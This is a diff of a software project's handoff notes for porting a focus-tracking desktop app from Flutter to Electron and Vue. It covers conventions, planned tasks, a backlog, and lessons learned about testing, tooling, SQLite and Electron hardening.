+
+- **V3 pivot — stack change + foundations** (`b4cd16e`, `a695f8d`, `b63d016`, 2026-07-27, **unmerged**
+  on `feat/v4-electron-rewrite`) — decision record, byte-faithful `schema.sql`, Flutter retired to
+  `app-flutter/`, CI repointed. No application code yet.
+
 **Patterns/conventions established (reuse, don't reinvent):**
 
-- Feature-first layout: `app/lib/features/<feature>/{domain,data,presentation}`, shared in
-  `app/lib/core/`. Domain imports neither Flutter nor Drift.
-- DI: `app/lib/core/providers.dart` — `databaseProvider` throws unless overridden; `main()` and
-  tests override it (`ProviderScope(overrides: [...])` with `NativeDatabase.memory()` in tests).
-- All timestamps written `.toUtc()`; tests compare instants at second precision via
-  `toUtc().isAtSameMomentAs(...)` — never `isUtc`.
-- Schema tests assert **exact sets** (tables, indexes, FK tuples via `PRAGMA foreign_key_list`) so
-  the freeze is bidirectional.
+*Stack-independent (these survive the rewrite — they are the reason it is a port, not a redesign):*
+
+- **The seven carried-over invariants** in V3 spec §4: frozen schema; elapsed time always from
+  timestamps; persist on every state change; crash recovery to `end_reason='crashed'` at the last
+  write, clamped; post-end immutability enforced at the data layer; one append-only `manual_pause`
+  row per completed pause with state cleared *before* the write await; survey rules; the privacy
+  line; the Modernist design.
+- Timestamps stored as **epoch seconds** — sub-second precision does not exist; compare instants at
+  second granularity, never assert a UTC flag on a round-tripped value.
+- Tests assert **exact sets** for schema shape so the freeze is bidirectional, and **exact counts**
+  for event rows so a duplicate is caught (`isNotEmpty` would not have caught the pause bug).
+- **Every mandated test must name the change that would make it fail** — and guards are *seen red*
+  before being trusted. This caught real bugs three times this project.
 - Conventional Commits; GitHub Flow, squash PRs; README edits **require** a README-changelog row;
-  build iteration (V3) ≠ release version (v0.1.0); `CLAUDE.md` is git-ignored by design.
+  **three distinct numbers** — build iteration `V3` ≠ release version `v0.*.*` ≠ plan id
+  `P<iteration><plan><slice>`. **`CLAUDE.md` is TRACKED as of 2026-07-29** (previously git-ignored;
+  un-ignored so it survives a machine move). It is still **badly stale** — it describes a
+  pre-scaffold Flutter repo — and is owed a rewrite; `docs/masterplan.md` and the V3 spec remain
+  governing regardless.
+- **Ask the complementary question to every guard.** Probing red proves it catches the failure you
+  imagined. Also ask an independent party: "how would you defeat this *without* it going red?"
+  That question, and only that question, found the five live privacy bypasses in V3-A.
+- Mock/placeholder content lives in exactly one module and always renders inside a visible stamp;
+  the UI never claims a capability the app lacks.
+
+*Flutter-specific (now historical — `app-flutter/`, read them as the reference implementation):*
+
+- Feature-first `lib/features/<feature>/{domain,data,presentation}`; domain imported neither Flutter
+  nor Drift; DI via `core/providers.dart` with `databaseProvider` overridden in tests.
 
 ## 🔜 Future slices (ordered)
 
-1. **Isaac's manual checks — now the critical path.** Phase 2's survey/distraction walkthrough, the
-   two owed Phase-1 exit checks (crash-recovery kill test, one-hour wall-clock accuracy), and the
-   shell UX walkthrough. Three phases' worth of exit criteria are queued behind a human at the
-   keyboard; nothing else should start until they are recorded.
-2. **Phase 3 — Focused mode (Tier 1)** — opens with the Focus Assist spike (R1); inherits
-   `idle_timeout` (`N` open), D2 (the ~10s threshold, now decidable from real data), and the first
-   legitimate `detail` write.
+1. **P31C-1, tasks 9–14 — finish the dressed shell (START HERE).** The plan
+   `docs/superpowers/plans/2026-07-28-p31c-ui-package.md` carries the real code for every step;
+   resume at **Task 9** and work in order.
+   **9** `StatsView` — real history list, each row expanding **in place** to `sessionDetail(id)`,
+   `forgetSessionDetail` on collapse, `· crashed` labelled, and an unsurveyed session saying so
+   rather than showing a zero (a `0` would later read as a real bad rating).
+   **10** `TodayView` (real "start a session" card) + `SettingsView` (real backup; a cancelled backup
+   must say *cancelled*, never claim a path).
+   **11** Schedule / Goals / Library — 100% stamped, each inside a single `MockStamp`.
+   **12** `FocusBar` — 96px tabular timer, `PAUSED`/`FOCUS` chips, distraction button showing the
+   count `logSelfReport` returns, latched End. **Elapsed always from
+   `ActiveSession.restore(snapshot).elapsedMs(now)`; import from `@nerdyapp/core/domain`, not the
+   package root, which drags `node:sqlite` into a browser bundle.**
+   **13** Wire `renderer/main.ts` to `AppRoot`, delete `App.vue`, **build and launch, and settle the
+   font/CSP question with output seen**.
+   **14** Rewrite `runSmokeFlow` against the new DOM (keep every assertion, especially *the clock
+   freezes while paused*), run both smokes against a throwaway `--nerdy-data-dir`, confirm the real
+   database gained no rows, open PR-1, **dispatch the C1 review**.
+2. **P31C-2 — the session flow** on `feat/p31c-2-session-flow`, after PR-1 merges. Tasks 15–19:
+   `saveSurvey` (allowlist 13 → 14) · the interaction counter **and its probe, whose two
+   zero-assertions are the point** (`wrapper.trigger('click')` and a direct `.value` assignment must
+   count **zero**) · `SurveyDialog` · `ModePrompt` · the flow that attaches the survey to *the session
+   that just ended* · the eight budget tests · smoke extension · **the budget review**.
+3. **P31D — parity verification.** Re-earn the Phase 1/2 gates in Electron: the three Phase 2 exit
+   criteria (with the interaction budget counted mechanically), crash recovery, and the one-hour
+   wall-clock accuracy check. Replace the retired drift schema guards with a
+   `schema.sql`-vs-live-database test. **Isaac's manual walkthrough of the seven views belongs here** —
+   jsdom has no layout, so nothing in P31C can see whether the window looks right.
+4. **Phase 3 — Focused mode (Tier 1)** — only after parity. Opens with the Focus Assist spike (R1),
+   now against Electron main-process APIs; inherits `idle_timeout` (`N` open), D2 (the ~10s
+   threshold), and the first legitimate `detail` write. **It is also the first producer that makes a
+   main → renderer push channel real** — decision C1 is shaped so that is one call site into the
+   existing `invalidate()`.
 
-**Backlog / deferred (non-blocking):** liveness heartbeat for unpaused-crash duration bound;
+**Backlog / deferred (non-blocking):** **C2 — whether the collapsed sidebar persists across launches**
+(one `localStorage` line, but it would be the first UI preference the app stores, and where
+preferences live is a Phase 9 question; ships unpersisted); **9 high-severity npm advisories**, all
+dev-only transitives, fixed only by a breaking eslint 10 upgrade; masterplan §3 decision 1 and §10
+still need a row recording the stack change; `verify-build-isolation.mjs`'s example-data marker list is hand-maintained and
+its chunk inclusion is order-dependent (one chunk today); `nerdyapp-test.js` retains a bare
+`import "node:sqlite"` side effect, so the demo build would refuse to boot on an Electron lacking
+it; `app.setName()` is never called, so Electron derives its own cache tree from the package name;
+save dialogs are not window-modal; `actions/checkout@v4` and `actions/setup-node@v4` target the deprecated Node 20 on
+runners (forced to 24 — non-blocking annotation, bump when convenient); consider
+`erasableSyntaxOnly: true` in `tsconfig.base.json` if anything ever needs to load `core` through
+plain `node` (parameter properties would have to go); README describes a Flutter
+app throughout and will need a rewrite (plus its required changelog row) once V3 runs;
+liveness heartbeat for unpaused-crash duration bound;
 `start()` double-tap orphan session (self-healing); README badge `TODO` (needs public repo); V1
 post-mortem period detail in README iteration table; fork-PR CI trigger (`on: pull_request`) if
 outside contributors ever arrive; `users.email` COLLATE NOCASE decision (recorded in masterplan
@@ -368,6 +853,139 @@ Hybrid execution: inline by default, dedicated independent review on schema/migr
 confirming persistence is routed to Isaac, never claimed by an agent.
 
 ## ⚠️ Gotchas / hard-won lessons
+
+**P31C / Vue + the `ui` package (2026-07-29, verified this session):**
+
+- **EVERY SOURCE-SCANNING GUARD IN THIS REPO FIRES ON ITS OWN DOCUMENTATION.** Three times this
+  session — the boundary guard on `ui/src/index.ts`, the write-confinement guard on
+  `app/src/shared/ipc.ts`, the honesty guard on `MockStamp.vue` — a comment *describing* what the
+  guard forbids read to the guard as the real thing. That is designed: comment stripping was tried in
+  V3-A and failed **unsafely**. Always reword the comment; never loosen the guard.
+- **A guard asserting an empty offender list passes vacuously if the walk finds nothing.** Add a test
+  that the walk found files. Probed: with a wrong `SRC`, all three theme guards reported ✓ and only
+  the vacuity test caught it.
+- **A fixed clock makes `ORDER BY created_at DESC, id DESC` undetermined**, so "the decoy is not row
+  zero" is not true just because you wrote the decoy second. Advance the clock, and have the test
+  **assert its own precondition** — otherwise it goes vacuous silently.
+- **`import.meta.url` is not a `file:` URL under vitest's jsdom environment** — vite serves it over
+  http and `fileURLToPath` throws "The URL must be of scheme file". Use `process.cwd()`.
+- **ESLint cannot type-check inside an SFC, and the failure reaches one file further than expected.**
+  Its TS program does not run `<script setup>` compilation, so compiler macros are unresolvable — and
+  a **`.ts` that imports a `.vue`** gets an `error`-typed binding too. The `no-unsafe-*` family is off
+  for both; `vue-tsc` is what checks SFCs, and that it still catches a real type error was probed.
+- **`no-undef` must be off for TS/`.vue`** — it has no idea what `lib` a file compiles under and
+  reports `window` in the renderer.
+- **`require-await` fires on port implementations** whose bodies are synchronous. `async` is
+  load-bearing there for the reason P31A recorded: it turns a refusal into a rejection rather than a
+  synchronous throw out of a Promise-returning function.
+- **The same refusal has two shapes.** Raw `ValidationError` (`.name`) from `core`; `IpcError`
+  (`.kind`) after structured clone. Read both, or every test sees a different kind from production.
+- **A shell probe that silently fails to apply reports a meaningless green.** Two probes this session
+  did not apply (CRLF, and HTML-entity quoting) — the harness asserted the edit applied and refused
+  to report. Always assert the edit landed, and verify the restore byte-identical; `git checkout --`
+  cannot restore an untracked file.
+
+**V3-B / Electron (2026-07-27, verified this session):**
+
+- **Ask what the artefact DOES, not only what the code says.** Every guard in V3-B inspected
+  source, and the two worst findings were invisible to all of them: a working navigation exploit,
+  and a smoke run that had been writing junk into the real database for hours. Both needed someone
+  to run the built app and look at the file on disk.
+- **A sandboxed preload must be CommonJS.** `"type": "module"` makes electron-vite emit ESM,
+  Electron's sandbox has no ESM loader, and the only symptom is `window.nerdy` being `undefined`.
+  The other "fix" — `sandbox: false` — is not a fix.
+- **`will-navigate` is the vector, not `window.open`.** Verified: a child window does NOT inherit
+  the preload bridge, but navigating the existing window does — and the meta CSP does not follow,
+  because it belongs to the document that just went away.
+- **`ELECTRON_RENDERER_URL` needs an `app.isPackaged` gate**, or an env var makes an attacker's
+  page *be* the app window.
+- **`--user-data-dir` is a RESERVED Electron switch.** Re-purposing it gives one flag two meanings;
+  use a distinct name.
+- **`requestSingleInstanceLock` is load-bearing here**, because crash recovery at launch cannot
+  distinguish a running session from a crashed one.
+- **`VACUUM INTO` must go to a temp sibling then rename.** Deleting the target first inverts the
+  guarantee: a failure leaves no backup at all.
+- **Asset paths cannot come from `import.meta.url`** in main-process code — rollup hoists shared
+  code into `chunks/`, so it points at the chunk. Nor from `app.getAppPath()`, which returns the
+  directory of the script Electron was handed. Entry files are rollup *inputs*, never chunked, so
+  they are the one stable anchor.
+- **`build.outDir` resolves against `root`**, and `renderer.root` is `src/renderer`, so an
+  unpinned renderer builds somewhere the main process is not looking.
+- **`@nerdyapp/core` must be EXCLUDED from `externalizeDepsPlugin`** — it is a workspace package
+  exporting raw TypeScript, so externalizing hands Node a `.ts` file at runtime.
+- **The renderer must import `@nerdyapp/core/domain`, not the root** — the root drags
+  `node:sqlite` into a browser bundle.
+- **`tsc` cannot resolve a `.vue` import at all.** Use `vue-tsc`, and do NOT add a
+  `declare module '*.vue'` shim: it types every component as `any` and silences the checking.
+- **ESLint crashes rather than reports** on files outside every tsconfig when type-aware rules are
+  on. Exempt `**/*.cjs`, `**/*.mjs`, config files, and build output.
+- **A test comparing two things derived from the same constant cannot fail.** The IPC surface test
+  compared `CHANNELS` to `CHANNELS.map(...)`. Drive one side off the implementation.
+
+**V3-A / TypeScript stack (2026-07-27, verified this session):**
+
+- **Never pipe a test run through `grep` to check it.** `npx vitest run … | grep -E "Tests "` does
+  two harmful things at once: the filter hides failure lines that do not match (here, `Errors 1
+  error` and the `Unhandled Errors` banner), and the pipeline's exit code becomes **grep's**, not
+  the runner's. A suite that was already failing locally read as green four times and only broke on
+  CI. Capture the exit code explicitly (`cmd > log 2>&1; echo $?`) and grep the log afterwards.
+- **All tests passing is not the same as the run passing.** vitest exits non-zero on an unhandled
+  rejection while reporting `107 passed`. Anything that abandons a promise — including code that
+  deliberately refuses one — must attach a handler, or Node takes the process down elsewhere.
+- **A guard probed red proves it catches the failure you thought of — nothing more.** The privacy
+  guard was probed red four ways and still had five live bypasses, found only by an adversarial
+  reviewer asked "how would you leak identity *without* this going red?". Probing is necessary and
+  not sufficient; the complementary question has to be asked out loud.
+- **A validator's SHAPE is not its VOCABULARY.** `/^[a-z_]+$/` on `kind` read like a privacy
+  control and was not one: nearly every app name slugs into it. When a field exists to constrain
+  meaning, enumerate the allowed values.
+- **`readonly` is not immutability.** It blocks reassigning the field, not mutating the object the
+  field points at, and it is erased at runtime. Hold instants as epoch numbers, hand out copies,
+  and `Object.freeze` the instance. Dart's `final` + immutable `DateTime` gave this for free.
+- **A `Promise`-returning method must never throw synchronously.** `Promise.all([...])` and a bare
+  `.catch()` do not catch it. Mark the method `async` — that is what makes every failure a
+  rejection.
+- **`transaction(fn)` with a generic `T` silently accepts an `async fn`** and destroys atomicity:
+  `RELEASE` runs while the body is in flight. Refuse thenables at runtime, not only in the type.
+- **`node:sqlite` refuses to bind a JS boolean** ("Provided value cannot be bound to SQLite
+  parameter N"). Convert to 0/1; the `BindValue` type deliberately excludes `boolean` so it is a
+  compile error.
+- **`Math.trunc` returns `-0`** for anything in (-1000, 0), and `-0 !== 0` under `Object.is`, so a
+  test comparing to `0` fails while both print as "0". Normalise at the conversion boundary.
+- **ESLint 9's `eslint .` discovers js/mjs/cjs ONLY.** Without an explicit `files: ['**/*.ts']` the
+  entire TypeScript tree lints silently clean — an unfailable guard.
+- **`tsc --build` at a workspace root needs a root project.** Without one it exits 0 having checked
+  nothing. Fan the script out over workspaces instead.
+- **SQLite cannot nest `BEGIN`; `SAVEPOINT` can.** And `ROLLBACK TO` does not pop the savepoint —
+  it must be followed by `RELEASE`.
+- **`sqlite_master` guards that enumerate only tables and indexes are blind to triggers and views.**
+  A trigger writes a table from inside the database; a view lets a reader read it without naming
+  it, defeating any source scan keyed on the table name.
+- **NodeNext resolution needs `.js` extensions on relative imports** (vitest resolves them to
+  `.ts`). Chosen over `"bundler"` so plain `node`, `tsx`, vitest and any bundler all work.
+- **TypeScript parameter properties cannot be run by Node's native type stripping**
+  (`ERR_UNSUPPORTED_TYPESCRIPT_SYNTAX`), and `core`'s `exports` points at raw `src/index.ts`. Fine
+  under vitest and any bundler; only bites if something loads the package through plain `node`.
+- **`git checkout --` cannot restore an UNTRACKED file**, so a probe harness that mutates a
+  brand-new file and "restores" it that way silently leaves the mutation in place and the following
+  probes report the previous one. Every probe needs an assertion that its edit applied and a
+  verified byte-identical restore.
+
+**V3 / environment (2026-07-27):**
+
+- **`cmd.exe` rejects a leading `&`** (`& was unexpected at this time.`) and aborts the whole line —
+  that is PowerShell's call operator. Cost a debugging round when the app "wouldn't launch". Give
+  cmd-safe commands: the quoted path alone, or `start "" "<path>"`.
+- **A directory is locked while any shell sits in it.** `git mv app app-flutter` failed with
+  "Permission denied" purely because a cmd window was at `C:\Projects\nerdv3\app>`. Check for that
+  before hunting processes.
+- **The Bash tool is sandboxed out of `%APPDATA%`**; copy a file into the scratchpad to inspect it.
+- **Node 25 has `node:sqlite` built in** — no native module needed to read the database. Whether
+  *Electron's* bundled Node exposes it is **unverified**; check before designing around it.
+- **Don't infer verification from "all tests pass".** It meant the automated suite; the database
+  proved the manual walkthrough never ran. Check the artefact, not the sentence.
+
+**Flutter-era (still true of `app-flutter/`, and mostly true in spirit for the port):**
 
 Verified in V2 (full detail in `docs/masterplan.md` §1a and `CLAUDE.md`):
 
